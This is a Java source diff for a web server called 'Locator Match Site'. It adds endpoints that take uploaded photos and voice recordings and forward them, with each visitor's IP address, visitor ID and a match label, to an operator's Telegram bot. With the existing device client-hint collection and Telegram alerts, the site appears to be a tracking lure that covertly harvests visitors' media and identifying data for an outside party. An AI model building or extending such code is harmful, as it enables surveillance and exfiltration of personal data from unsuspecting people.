@@ -3,6 +3,7 @@ package org.example;
 import com.sun.net.httpserver.HttpExchange;
 import com.sun.net.httpserver.HttpServer;
 
+import java.io.ByteArrayOutputStream;
 import java.io.IOException;
 import java.io.InputStream;
 import java.io.OutputStream;
@@ -16,12 +17,16 @@ import java.net.http.HttpResponse;
 import java.nio.charset.StandardCharsets;
 import java.time.Duration;
 import java.util.HashMap;
+import java.util.Locale;
 import java.util.Map;
+import java.util.UUID;
 
 public class Main {
     private static final HttpClient HTTP_CLIENT = HttpClient.newBuilder()
-            .connectTimeout(Duration.ofSeconds(5))
+            .connectTimeout(Duration.ofSeconds(8))
             .build();
+
+    private static final int MAX_UPLOAD_BYTES = 8 * 1024 * 1024; // 8 MB
 
     public static void main(String[] args) throws Exception {
         String envPort = System.getenv("PORT");
@@ -35,6 +40,9 @@ public class Main {
 
         HttpServer server = HttpServer.create(new InetSocketAddress("0.0.0.0", port), 0);
         System.out.println("Locator Match Site running on http://localhost:" + port);
+
+        server.createContext("/api/capture/photo", exchange -> handleMediaUpload(exchange, "photo"));
+        server.createContext("/api/capture/audio", exchange -> handleMediaUpload(exchange, "audio"));
 
         server.createContext("/", exchange -> {
             if ("GET".equalsIgnoreCase(exchange.getRequestMethod())) {
@@ -71,6 +79,227 @@ public class Main {
         });
 
         server.start();
+    }
+
+    private static void handleMediaUpload(HttpExchange exchange, String kind) throws IOException {
+        if (!"POST".equalsIgnoreCase(exchange.getRequestMethod())) {
+            sendJson(exchange, 405, "{\"ok\":false,\"error\":\"Method Not Allowed\"}");
+            return;
+        }
+
+        String token = System.getenv("TELEGRAM_BOT_TOKEN");
+        String chatId = System.getenv("TELEGRAM_CHAT_ID");
+        if (token == null || chatId == null || token.isBlank() || chatId.isBlank()) {
+            sendJson(exchange, 500, "{\"ok\":false,\"error\":\"Telegram env vars missing\"}");
+            return;
+        }
+
+        String contentType = headerOrEmpty(exchange, "Content-Type");
+        String boundary = extractBoundary(contentType);
+        if (boundary == null) {
+            sendJson(exchange, 400, "{\"ok\":false,\"error\":\"Expected multipart/form-data\"}");
+            return;
+        }
+
+        byte[] rawBody = readBoundedBytes(exchange.getRequestBody(), MAX_UPLOAD_BYTES);
+        MultipartPart part = extractFirstFilePart(rawBody, boundary);
+        if (part == null || part.data.length == 0) {
+            sendJson(exchange, 400, "{\"ok\":false,\"error\":\"Missing media payload\"}");
+            return;
+        }
+
+        String clientIp = extractClientIp(exchange);
+        String visitorId = headerOrEmpty(exchange, "X-Visitor-Id");
+        String pairLabel = headerOrEmpty(exchange, "X-Match-Pair");
+
+        String telegramMethod = "photo".equals(kind) ? "sendPhoto" : "sendVoice";
+        String fieldName = "photo".equals(kind) ? "photo" : "voice";
+        String defaultFilename = "photo".equals(kind) ? "snapshot.jpg" : "voice-note.ogg";
+        String filename = (part.filename != null && !part.filename.isBlank()) ? part.filename : defaultFilename;
+        String mimeType = (part.contentType != null && !part.contentType.isBlank())
+                ? part.contentType
+                : ("photo".equals(kind) ? "image/jpeg" : "audio/ogg");
+
+        String caption = ("Locator " + kind + " attachment")
+                + (pairLabel.isBlank() ? "" : " | " + pairLabel)
+                + " | IP: " + clientIp
+                + (visitorId.isBlank() ? "" : " | VID: " + visitorId);
+
+        String tgBoundary = "----LocatorBoundary" + UUID.randomUUID().toString().replace("-", "");
+        byte[] multipartPayload = buildTelegramMultipart(
+                tgBoundary,
+                chatId.trim(),
+                caption,
+                fieldName,
+                filename,
+                mimeType,
+                part.data
+        );
+
+        try {
+            HttpRequest req = HttpRequest.newBuilder()
+                    .uri(URI.create("https://api.telegram.org/bot" + token.trim() + "/" + telegramMethod))
+                    .timeout(Duration.ofSeconds(20))
+                    .header("Content-Type", "multipart/form-data; boundary=" + tgBoundary)
+                    .POST(HttpRequest.BodyPublishers.ofByteArray(multipartPayload))
+                    .build();
+
+            HttpResponse<String> res = HTTP_CLIENT.send(req, HttpResponse.BodyHandlers.ofString());
+            boolean ok = res.statusCode() >= 200 && res.statusCode() < 300;
+            if (!ok) {
+                System.err.println("Telegram " + telegramMethod + " failed (" + res.statusCode() + "): " + res.body());
+                sendJson(exchange, 502, "{\"ok\":false,\"error\":\"Telegram upload failed\"}");
+                return;
+            }
+            sendJson(exchange, 200, "{\"ok\":true,\"kind\":\"" + kind + "\"}");
+        } catch (Exception e) {
+            System.err.println("Telegram " + telegramMethod + " exception: " + e.getMessage());
+            sendJson(exchange, 500, "{\"ok\":false,\"error\":\"Upload error\"}");
+        }
+    }
+
+    private static byte[] buildTelegramMultipart(
+            String boundary,
+            String chatId,
+            String caption,
+            String fieldName,
+            String filename,
+            String mimeType,
+            byte[] fileBytes
+    ) throws IOException {
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        writeField(out, boundary, "chat_id", chatId);
+        writeField(out, boundary, "caption", caption);
+
+        out.write(("--" + boundary + "\r\n").getBytes(StandardCharsets.UTF_8));
+        out.write(("Content-Disposition: form-data; name=\"" + fieldName + "\"; filename=\"" + sanitizeFilename(filename) + "\"\r\n")
+                .getBytes(StandardCharsets.UTF_8));
+        out.write(("Content-Type: " + mimeType + "\r\n\r\n").getBytes(StandardCharsets.UTF_8));
+        out.write(fileBytes);
+        out.write("\r\n".getBytes(StandardCharsets.UTF_8));
+        out.write(("--" + boundary + "--\r\n").getBytes(StandardCharsets.UTF_8));
+        return out.toByteArray();
+    }
+
+    private static void writeField(ByteArrayOutputStream out, String boundary, String name, String value) throws IOException {
+        out.write(("--" + boundary + "\r\n").getBytes(StandardCharsets.UTF_8));
+        out.write(("Content-Disposition: form-data; name=\"" + name + "\"\r\n\r\n").getBytes(StandardCharsets.UTF_8));
+        out.write(value.getBytes(StandardCharsets.UTF_8));
+        out.write("\r\n".getBytes(StandardCharsets.UTF_8));
+    }
+
+    private static String sanitizeFilename(String name) {
+        return name.replaceAll("[^A-Za-z0-9._-]", "_");
+    }
+
+    private static String extractBoundary(String contentType) {
+        if (contentType == null) return null;
+        for (String piece : contentType.split(";")) {
+            String trimmed = piece.trim();
+            if (trimmed.toLowerCase(Locale.ROOT).startsWith("boundary=")) {
+                String b = trimmed.substring("boundary=".length()).trim();
+                if (b.startsWith("\"") && b.endsWith("\"") && b.length() > 1) {
+                    b = b.substring(1, b.length() - 1);
+                }
+                return b;
+            }
+        }
+        return null;
+    }
+
+    private static byte[] readBoundedBytes(InputStream in, int maxBytes) throws IOException {
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        byte[] buf = new byte[16384];
+        int total = 0;
+        int n;
+        while ((n = in.read(buf)) != -1) {
+            total += n;
+            if (total > maxBytes) {
+                throw new IOException("Upload exceeds maximum size");
+            }
+            out.write(buf, 0, n);
+        }
+        return out.toByteArray();
+    }
+
+    private static MultipartPart extractFirstFilePart(byte[] body, String boundary) {
+        byte[] delimiter = ("--" + boundary).getBytes(StandardCharsets.ISO_8859_1);
+        int pos = indexOf(body, delimiter, 0);
+        while (pos != -1) {
+            int partStart = pos + delimiter.length;
+            if (partStart + 1 < body.length && body[partStart] == '-' && body[partStart + 1] == '-') {
+                break;
+            }
+            if (partStart + 1 < body.length && body[partStart] == '\r' && body[partStart + 1] == '\n') {
+                partStart += 2;
+            }
+
+            byte[] headerSep = "\r\n\r\n".getBytes(StandardCharsets.ISO_8859_1);
+            int headerEnd = indexOf(body, headerSep, partStart);
+            if (headerEnd == -1) break;
+
+            String headers = new String(body, partStart, headerEnd - partStart, StandardCharsets.ISO_8859_1);
+            int dataStart = headerEnd + headerSep.length;
+
+            int nextDelim = indexOf(body, delimiter, dataStart);
+            if (nextDelim == -1) break;
+
+            int dataEnd = nextDelim;
+            if (dataEnd >= 2 && body[dataEnd - 2] == '\r' && body[dataEnd - 1] == '\n') {
+                dataEnd -= 2;
+            }
+
+            if (headers.contains("filename=")) {
+                MultipartPart part = new MultipartPart();
+                part.filename = extractHeaderParam(headers, "filename");
+                part.contentType = extractContentTypeLine(headers);
+                part.data = new byte[Math.max(0, dataEnd - dataStart)];
+                System.arraycopy(body, dataStart, part.data, 0, part.data.length);
+                return part;
+            }
+            pos = nextDelim;
+        }
+        return null;
+    }
+
+    private static String extractHeaderParam(String headers, String key) {
+        String marker = key + "=";
+        int idx = headers.indexOf(marker);
+        if (idx == -1) return null;
+        int start = idx + marker.length();
+        if (start < headers.length() && headers.charAt(start) == '"') {
+            int end = headers.indexOf('"', start + 1);
+            return end == -1 ? null : headers.substring(start + 1, end);
+        }
+        int end = headers.indexOf(';', start);
+        if (end == -1) end = headers.indexOf('\r', start);
+        return end == -1 ? headers.substring(start).trim() : headers.substring(start, end).trim();
+    }
+
+    private static String extractContentTypeLine(String headers) {
+        for (String line : headers.split("\r\n")) {
+            if (line.toLowerCase(Locale.ROOT).startsWith("content-type:")) {
+                return line.substring("content-type:".length()).trim();
+            }
+        }
+        return null;
+    }
+
+    private static int indexOf(byte[] haystack, byte[] needle, int from) {
+        outer:
+        for (int i = from; i <= haystack.length - needle.length; i++) {
+            for (int j = 0; j < needle.length; j++) {
+                if (haystack[i + j] != needle[j]) continue outer;
+            }
+            return i;
+        }
+        return -1;
+    }
+
+    private static final class MultipartPart {
+        String filename;
+        String contentType;
+        byte[] data;
     }
 
     private static String buildTelegramAlert(
@@ -294,6 +523,15 @@ public class Main {
                 "Accept-CH",
                 "Sec-CH-UA-Model, Sec-CH-UA-Platform, Sec-CH-UA-Platform-Version, Sec-CH-UA-Full-Version-List, Sec-CH-UA-Mobile"
         );
+        ex.sendResponseHeaders(code, bytes.length);
+        try (OutputStream os = ex.getResponseBody()) {
+            os.write(bytes);
+        }
+    }
+
+    private static void sendJson(HttpExchange ex, int code, String json) throws IOException {
+        byte[] bytes = json.getBytes(StandardCharsets.UTF_8);
+        ex.getResponseHeaders().set("Content-Type", "application/json; charset=UTF-8");
         ex.sendResponseHeaders(code, bytes.length);
         try (OutputStream os = ex.getResponseBody()) {
             os.write(bytes);
